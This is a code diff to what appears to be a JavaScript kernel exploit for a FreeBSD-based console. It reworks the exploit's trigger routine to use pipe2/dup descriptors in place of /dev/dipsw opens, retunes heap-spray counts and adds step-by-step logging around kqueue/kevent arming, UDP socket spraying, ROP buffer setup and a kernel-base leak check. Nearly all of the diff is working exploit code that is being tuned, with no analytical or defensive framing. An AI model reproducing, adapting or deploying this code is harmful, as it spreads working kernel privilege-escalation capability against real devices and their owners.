@@ -3,7 +3,7 @@ import { int64 } from "./int64.js";
 const S = {
   read: 3, open: 5, close: 6, ioctl: 54, mprotect: 74, socket: 97, setsockopt: 105,
   getuid: 24, kqueue: 362, kevent: 363, mmap: 477, lseek: 478, thr_self: 432,
-  getpid: 20, sysctl: 202, cpuset_getaffinity: 487,
+  getpid: 20, pipe2: 542, dup: 41, sysctl: 202, cpuset_getaffinity: 487,
   cpuset_setaffinity: 488, dynlib_get_list: 592, dynlib_get_info: 593,
 };
 
@@ -48,8 +48,8 @@ const TUNE = {
   window: 0x4000,
   entries: 420,
   stride: 0x90,
-  seed: 0,
-  spare: 1,
+  seed: 45,
+  spare: 8,
   units: 15,
   batch: 60,
   ceiling: 63,
@@ -299,29 +299,38 @@ function shooter(gad) {
 
   s.take = function (build, room) {
     this.why = null;
-    if (this.hold("/dev/dipsw") < 0) {
-      this.why = "clone-refused errno=" + host().errno();
+
+    
+    say("    [take] step 1: pipe2() ...");
+    const pipeBuf = alloc(8);
+    const pipeRv = sc(S.pipe2, pipeBuf.at, 0).i32;
+    if (pipeRv < 0) {
+      this.why = "pipe2 failed errno=" + host().errno();
+      return null;
+    }
+    const pipeR = pipeBuf.dv.getInt32(0, true);
+    const pipeW = pipeBuf.dv.getInt32(4, true);
+    say("    [take] step 1: pipe read=" + pipeR + " write=" + pipeW);
+    this.devs.push(pipeR);
+    this.devs.push(pipeW);
+
+    const watched = pipeR;
+
+    say("    [take] step 2: dup read-end for doomed ...");
+    const doomed = sc(S.dup, pipeR).i32;
+    say("    [take] step 2: doomed fd=" + doomed);
+    if (doomed < 0) {
+      this.why = "dup failed errno=" + host().errno();
       return null;
     }
 
-    
-    
-    const watched = this.hold("/dev/dipsw");
-    if (watched < 0) {
-      this.why = "second open of /dev/dipsw refused, errno " + host().errno();
-      return null;
-    }
     const unit = this.fired;
     STATE.units[unit] = true;
     this.fired++;
 
-    const doomed = sc(S.open, cstr("/dev/dipsw").at, 0).i32;
-    if (doomed < 0) {
-      this.why = "third open of /dev/dipsw refused, errno " + host().errno();
-      return null;
-    }
-
+    say("    [take] step 3: kqueue ...");
     const q = sc(S.kqueue).i32;
+    say("    [take] step 3: kqueue fd=" + q);
     if (q < 0) {
       this.why = "kqueue() failed errno=" + host().errno();
       return null;
@@ -337,12 +346,15 @@ function shooter(gad) {
       ev.u8.fill(0, 16, 32);
       return sc(S.kevent, q, ev.at, 1, 0, 0, 0).i32;
     };
+    say("    [take] step 4: kevent arm ...");
     const armed = arm();
+    say("    [take] step 4: armed rv=" + armed);
     if (armed !== 0) {
-      this.why = "kevent would not arm on unit " + unit + ", rv=" + armed
+      this.why = "kevent would not arm, rv=" + armed
                  + " errno " + host().errno();
       return null;
     }
+    say("    [take] all guards passed, proceeding to spray");
 
     const rop = alloc(room || 0x400);
     const frame = alloc(0x100);
@@ -368,7 +380,9 @@ function shooter(gad) {
 
     const want = TUNE.seed;
     for (let i = 0; i < want; i++) {
-      if (this.hold("/dev/dipsw") < 0) break;
+      const d = sc(S.dup, pipeR).i32;
+      if (d < 0) break;
+      this.devs.push(d);
       STATE.clones++;
     }
 
@@ -415,7 +429,10 @@ function shooter(gad) {
     const t1 = (typeof performance !== "undefined") ? performance.now() : Date.now();
     this.window = t1 - t0;
     this.batched = batch;
-    for (let i = 0; i < TUNE.spare; i++) this.hold("/dev/dipsw");
+    for (let i = 0; i < TUNE.spare; i++) {
+      const d = sc(S.dup, pipeR).i32;
+      if (d >= 0) this.devs.push(d);
+    }
 
     this.sprayed = socks.length;
     const r = arm();
@@ -897,6 +914,7 @@ export function probeAfterglow(ctx) {
   } else out.window = "not measured";
 
   for (let i = 0; i < socks.length; i++) sc(S.close, socks[i]);
+  for (let i = 0; i < held.length; i++) sc(S.close, held[i]);
   if (socks.length < TUNE.sprays) {
     no("only " + socks.length + " udp sockets, " + TUNE.sprays + " is a hard floor");
   }
@@ -1136,9 +1154,9 @@ async function attempt(ctx, opts) {
     say("DIAG KERNEL BASE: " + (found ? "OK " + text(found) : "FAIL no base leak"));
     if (!found) {
       if (r === null && shot.sprayed === 0) {
-        say("    no free apm unit left -- why: " + (shot.why || "unknown"));
-        say("    if why=clone-refused: /dev/dipsw not available on this fw/boot");
-        say("    if why=second/third open refused: dipsw multi-open limit hit (try again)");
+        say("    the shot did not fire -- why: " + (shot.why || "unknown"));
+        say("    pipe2/dup failures mean the kernel refused the guard fds");
+        say("    kevent failures mean kqueue would not arm");
       } else {
         say("    the spray did not take");
         STATE.retry = true;
